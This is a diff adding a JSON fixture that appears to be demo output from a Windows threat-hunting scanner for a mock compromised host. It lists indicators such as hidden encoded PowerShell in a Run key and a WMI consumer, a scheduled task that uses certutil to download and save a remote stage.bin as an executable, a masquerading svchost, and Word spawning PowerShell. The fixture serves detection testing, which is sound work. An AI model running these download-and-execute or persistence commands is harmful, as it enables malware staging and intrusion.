@@ -1,0 +1,38 @@
+{
+  "os_family": "windows",
+  "hostname_label": "WIN-DEMO-COMPROMISED",
+  "telemetry": {
+    "memory_scanned_pids": 84,
+    "memory_jit_skipped_pids": 14,
+    "memory_denied_pids": 32
+  },
+  "skipped_checks": [
+    "MEM-WIN-RWX: 32 protected/SYSTEM/PPL process(es) could not be opened."
+  ],
+  "hunt_data": {
+    "suspicious_run_keys": [
+      "HKCU\\...\\Run::Updater = powershell -nop -w hidden -enc SQBFAFgA..."
+    ],
+    "suspicious_scheduled_tasks": [
+      "SyncTelemetry :: cmd.exe /c certutil -urlcache -f http://203.0.113.55/stage.bin C:\\Users\\Public\\temp\\s.exe"
+    ],
+    "wmi_event_consumers": [
+      "EvilWmiConsumer: powershell.exe -EncodedCommand ZQBjAGgAbwA="
+    ],
+    "unsigned_drivers": [
+      "UnsignedDemoKernelDrv.sys"
+    ],
+    "rwx_memory_processes": [
+      "notepad.exe (PID 4420): 2 private RWX region(s), 256 KB [C:\\Windows\\System32\\notepad.exe]"
+    ],
+    "masquerading_processes": [
+      "svchost.exe (PID 5102) running from C:\\Users\\Public\\svchost.exe"
+    ],
+    "unbacked_disk_processes": [
+      "ghost.exe (PID 6012) missing backing file C:\\Users\\Public\\Temp\\ghost.exe"
+    ],
+    "suspicious_live_commands": [
+      "Office/PDF spawn: winword.exe (PID 3110) -> powershell.exe (PID 3208): powershell -nop -enc SQBFAFgA"
+    ]
+  }
+}
